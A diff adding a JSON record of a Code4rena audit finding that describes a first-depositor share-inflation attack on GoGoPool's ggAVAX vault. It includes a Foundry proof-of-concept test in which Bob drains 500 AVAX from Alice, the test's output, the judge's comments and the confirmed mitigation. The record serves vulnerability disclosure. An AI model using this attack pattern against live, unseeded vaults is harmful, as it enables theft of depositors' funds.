@@ -1,0 +1,259 @@
+{
+  "assignment": {
+    "category": "vault_yield",
+    "modes": [
+      "content"
+    ],
+    "rule_ids": [
+      "vault_yield.share_inflation"
+    ],
+    "subcategory": "share_inflation"
+  },
+  "finding": {
+    "auditfirm_id": "2",
+    "auditfirms_auditfirm": {
+      "logo_square": "code4rena_square.png",
+      "name": "Code4rena"
+    },
+    "bookmarked": false,
+    "content": "\nInflation of `ggAVAX` share price can be done by depositing as soon as the vault is created.\n\nImpact:\n\n1.  Early depositor will be able steal other depositors funds\n2.  Exchange rate is inflated. As a result depositors are not able to deposit small funds.\n\n### Proof of Concept\n\nIf `ggAVAX` is not seeded as soon as it is created, a malicious depositor can deposit 1 WEI of AVAX to receive 1 share.<br>\nThe depositor can donate WAVAX to the vault and call `syncRewards`. This will start inflating the price.\n\nWhen the attacker front-runs the creation of the vault, the attacker:\n\n1.  Calls `depositAVAX` to receive 1 share\n2.  Transfers `WAVAX` to `ggAVAX`\n3.  Calls `syncRewards` to inflate exchange rate\n\nThe issue exists because the exchange rate is calculated as the ratio between the `totalSupply` of shares and the `totalAssets()`.<br>\nWhen the attacker transfers `WAVAX` and calls `syncRewards()`, the `totalAssets()` increases gradually and therefore the exchange rate also increases.\n\n` convertToShares  `: <https://github.com/code-423n4/2022-12-gogopool/blob/aec9928d8bdce8a5a4efe45f54c39d4fc7313731/contracts/contract/tokens/upgradeable/ERC4626Upgradeable.sol#L123>\n\n    \tfunction convertToShares(uint256 assets) public view virtual returns (uint256) {\n    \t\tuint256 supply = totalSupply; // Saves an extra SLOAD if totalSupply is non-zero.\n\n    \t\treturn supply == 0 ? assets : assets.mulDivDown(supply, totalAssets());\n    \t}\n\nIts important to note that while it is true that cycle length is 14 days, in practice time between cycles can very between 0-14 days.\nThis is because syncRewards validates that the next reward cycle is evenly divided by the length (14 days).\n\n`syncRewards`: <https://github.com/code-423n4/2022-12-gogopool/blob/aec9928d8bdce8a5a4efe45f54c39d4fc7313731/contracts/contract/tokens/TokenggAVAX.sol#L102>\n\n    \tfunction syncRewards() public {\n    ----------\n    \t\t// Ensure nextRewardsCycleEnd will be evenly divisible by `rewardsCycleLength`.\n    \t\tuint32 nextRewardsCycleEnd = ((timestamp + rewardsCycleLength) / rewardsCycleLength) * rewardsCycleLength;\n    ---------\n    \t}\n\nTherefore:\n\n*   The closer the call to `syncRewards` is to the next evenly divisible value of `rewardsCycleLength`, the closer the next  `rewardsCycleEnd` will be.\n*   The closer the delta between `syncRewards` calls is, the higher revenue the attacker will get.\n\nEdge case example:<br>\n`syncRewards` is called with the timestamp 1672876799, `syncRewards` will be able to be called again 1 second later.\n`(1672876799 + 14 days) / 14 days) * 14 days) = 1672876800`\n\nAdditionally, the price inflation causes a revert for users who want to deposit less then the donation (WAVAX transfer) amount, due to precision rounding when depositing.\n\n`depositAVAX`: <https://github.com/code-423n4/2022-12-gogopool/blob/aec9928d8bdce8a5a4efe45f54c39d4fc7313731/contracts/contract/tokens/TokenggAVAX.sol#L166>\n\n    \tfunction depositAVAX() public payable returns (uint256 shares) {\n    ------\n    \t\tif ((shares = previewDeposit(assets)) == 0) {\n    \t\t\trevert ZeroShares();\n    \t\t}\n    ------\n    \t}\n\n`previewDeposit` and ` convertToShares  `:<br>\n<https://github.com/code-423n4/2022-12-gogopool/blob/aec9928d8bdce8a5a4efe45f54c39d4fc7313731/contracts/contract/tokens/upgradeable/ERC4626Upgradeable.sol#L133><br>\n<https://github.com/code-423n4/2022-12-gogopool/blob/aec9928d8bdce8a5a4efe45f54c39d4fc7313731/contracts/contract/tokens/upgradeable/ERC4626Upgradeable.sol#L123>\n\n    \tfunction convertToShares(uint256 assets) public view virtual returns (uint256) {\n    \t\tuint256 supply = totalSupply; // Saves an extra SLOAD if totalSupply is non-zero.\n\n    \t\treturn supply == 0 ? assets : assets.mulDivDown(supply, totalAssets());\n    \t}\n    \tfunction previewDeposit(uint256 assets) public view virtual returns (uint256) {\n    \t\treturn convertToShares(assets);\n    \t}\n\n**Foundry POC**\n\nThe POC will demonstrate the below scenario:\n\n1.  Bob front-runs the vault creation.\n2.  Bob deposits 1 WEI of AVAX to the vault.\n3.  Bob transfers 1000 WAVAX to the vault.\n4.  Bob calls `syncRewards` when block.timestamp = `1672876799`.\n5.  Bob waits 1 second.\n6.  Bob calls `syncRewards` again. Share price fully inflated.\n7.  Alice deposits 2000 AVAX to vault.\n8.  Bob withdraws 1500 AVAX (steals 500 AVAX from Alice).\n9.  Alice share earns her 1500 AVAX (although she deposited 2000).\n\nAdditionally, the POC will show that depositors trying to deposit less then the donation amount will revert.\n\nAdd the following test to `TokenggAVAX.t.sol`: <https://github.com/code-423n4/2022-12-gogopool/blob/aec9928d8bdce8a5a4efe45f54c39d4fc7313731/test/unit/TokenggAVAX.t.sol#L108>\n\n    \tfunction testShareInflation() public {\n    \t\tuint256 depositAmount = 1;\n    \t\tuint256 aliceDeposit = 2000 ether;\n    \t\tuint256 donationAmount = 1000 ether;\n    \t\tvm.deal(bob, donationAmount  + depositAmount);\n    \t\tvm.deal(alice, aliceDeposit);\n    \t\tvm.warp(1672876799);\n\n    \t\t// create new ggAVAX\n    \t\tggAVAXImpl = new TokenggAVAX();\n    \t\tggAVAX = TokenggAVAX(deployProxy(address(ggAVAXImpl), address(guardian)));\n    \t\tggAVAX.initialize(store, ERC20(address(wavax)));\n\n    \t\t// Bob deposits 1 WEI of AVAX\n    \t\tvm.prank(bob);\n    \t\tggAVAX.depositAVAX{value: depositAmount}();\n    \t\t// Bob transfers 1000 AVAX to vault\n    \t\tvm.startPrank(bob);\n    \t\twavax.deposit{value: donationAmount}();\n    \t\twavax.transfer(address(ggAVAX), donationAmount);\n    \t\tvm.stopPrank();\n    \t\t// Bob Syncs rewards\n    \t\tggAVAX.syncRewards();\n\n    \t\t// 1 second has passed\n    \t\t// This can range between 0-14 days. Every seconds, exchange rate rises\n    \t\tskip(1 seconds);\n\n    \t\t// Alice deposits 2000 AVAX\n    \t\tvm.prank(alice);\n    \t\tggAVAX.depositAVAX{value: aliceDeposit}();\n\n    \t\t//Expectet revert when any depositor deposits less then 1000 AVAX\n    \t\tvm.expectRevert(bytes4(keccak256(\"ZeroShares()\")));\n    \t\tggAVAX.depositAVAX{value: 10 ether}();\n\n    \t\t// Bob withdraws maximum assests for his share\n    \t\tuint256 maxWithdrawAssets = ggAVAX.maxWithdraw(bob);\n    \t\tvm.prank(bob);\n    \t\tggAVAX.withdrawAVAX(maxWithdrawAssets);\n\n    \t\t//Validate bob has withdrawn 1500 AVAX \n    \t\tassertEq(bob.balance, 1500 ether);\n\n    \t\t// Alice withdraws maximum assests for her share\n    \t\tmaxWithdrawAssets = ggAVAX.maxWithdraw(alice);\n    \t\tggAVAX.syncRewards(); // to update accounting\n    \t\tvm.prank(alice);\n    \t\tggAVAX.withdrawAVAX(maxWithdrawAssets);\n\n    \t\t// Validate that Alice withdraw 1500 AVAX + 1 (~500 AVAX loss)\n    \t\tassertEq(alice.balance, 1500 ether + 1);\n    \t}\n\nTo run the POC, execute:\n\n    forge test -m testShareInflation -v\n\nExpected output:\n\n    Running 1 test for test/unit/TokenggAVAX.t.sol:TokenggAVAXTest\n    [PASS] testShareInflation() (gas: 3874399)\n    Test result: ok. 1 passed; 0 failed; finished in 8.71s\n\n### Tools Used\n\nVS Code, Foundry\n\n### Recommended Mitigation Steps\n\nWhen creating the vault add initial funds in order to make it harder to inflate the price.\nBest practice would add initial funds as part of the initialization of the contract (to prevent front-running).\n\n**[emersoncloud (GoGoPool) confirmed](https://github.com/code-423n4/2022-12-gogopool-findings/issues/209#issuecomment-1379257413)**\n\n**[Alex the Entreprenerd (judge) commented](https://github.com/code-423n4/2022-12-gogopool-findings/issues/209#issuecomment-1407738455):**\n > The Warden has shown how, by performing a small deposit, followed by a transfer, shares can be rebased, causing a grief in the best case, and complete fund loss in the worst case for every subsequent depositor.\n> \n> While the finding is fairly known, it's impact should not be understated, and because of this I agree with High Severity.\n> \n> I recommend watching this presentation by Riley Holterhus which shows possible mitigations for the attack:\n> https://youtu.be/_pO2jDgL0XE?t=601\n\n**[emersoncloud (GoGoPool) mitigated](https://github.com/code-423n4/2023-02-gogopool-mitigation-contest#mitigations-to-be-reviewed):**\n > Initialize ggAVAX with a deposit: [multisig-labs/gogopool#49](https://github.com/multisig-labs/gogopool/pull/49)\n\n**Status:** Mitigation confirmed by [RaymondFam](https://github.com/code-423n4/2023-02-gogopool-mitigation-contest-findings/issues/5) and [hansfriese](https://github.com/code-423n4/2023-02-gogopool-mitigation-contest-findings/issues/24).\n\n\n\n***\n\n",
+    "contest_id": "194",
+    "contest_link": "https://code4rena.com/contests/2022-12-gogopool-contest",
+    "contest_prize_txt": "$128,000 USDC",
+    "finders_count": 33,
+    "firm_logo_square": "code4rena_square.png",
+    "firm_name": "Code4rena",
+    "general_score": 4,
+    "github_link": "https://github.com/code-423n4/2022-12-gogopool-findings/issues/209",
+    "id": "8826",
+    "impact": "HIGH",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "dic0de"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "WatchDogs"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Arbor-Finance"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "SEVEN"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "ladboy233"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "koxuan"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "0xSmartContract"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "HE1M"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Qeew"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "peanuts"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Breeje"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "eierina"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "0xNazgul"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "TomJ"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "btk"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "IllIllI"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "fs0c"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "sces60107"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "0xbepresent"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "yongskiws"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "hansfriese"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "SmartSek"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "ak1"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "0xdeadbeef0x"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "0xLad"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "datapunk"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Rolezn"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "SamGMK"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "tonisives"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "unforgiven"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "rvierdiiev"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "ck"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Front-Running"
+        }
+      },
+      {
+        "tags_tag": {
+          "title": "First Depositor Issue"
+        }
+      },
+      {
+        "tags_tag": {
+          "title": "Share Inflation"
+        }
+      }
+    ],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "71",
+    "protocol_name": "GoGoPool",
+    "protocols_protocol": {
+      "name": "GoGoPool",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Liquid Staking"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "CDP"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Yield"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Cross Chain"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Staking Pool"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 5,
+    "read": false,
+    "report_date": {},
+    "slug": "h-05-inflation-of-ggavax-share-price-by-first-depositor-code4rena-gogopool-gogopool-contest-git",
+    "source_link": "https://code4rena.com/reports/2022-12-gogopool",
+    "sponsor_link": "https://twitter.com/GoGoPool_",
+    "sponsor_name": "GoGoPool",
+    "summary": "\nA bug report was submitted for the contract ERC4626Upgradeable.sol, which is part of the code-423n4/2022-12-gogopool repository. The bug report states that inflation of ggAVAX share price can be done by depositing as soon as the vault is created, potentially allowing an early depositor to steal other depositors funds and exchange rate to be inflated, making it difficult for small depositors to deposit funds. The bug is caused by the exchange rate being calculated as the ratio between the totalSupply of shares and the totalAssets(), and the closer the call to syncRewards is to the next evenly divisible value of rewardsCycleLength, the higher the revenue the attacker will get. The bug is demonstrated in a Proof of Concept (POC) which shows Bob front-running the vault creation, depositing 1 WEI of AVAX to receive 1 share, transferring 1000 WAVAX to the vault and calling syncRewards when the block.timestamp is 1672876799, then waiting 1 second and calling syncRewards again. Alice then deposits 2000 AVAX to the vault, but Bob is able to withdraw 1500 AVAX, stealing 500 AVAX from Alice. The POC also shows that depositors trying to deposit less than the donation amount will revert. To mitigate the bug, it is recommended to add initial funds as part of the initialization of the contract (to prevent front-running). The bug can be tested using the Foundry POC, which is added to TokenggAVAX.t.sol, and can be tested by running the command `forge test -m testShareInflation -v`.",
+    "title": "[H-05] Inflation of ggAVAX share price by first depositor"
+  }
+}
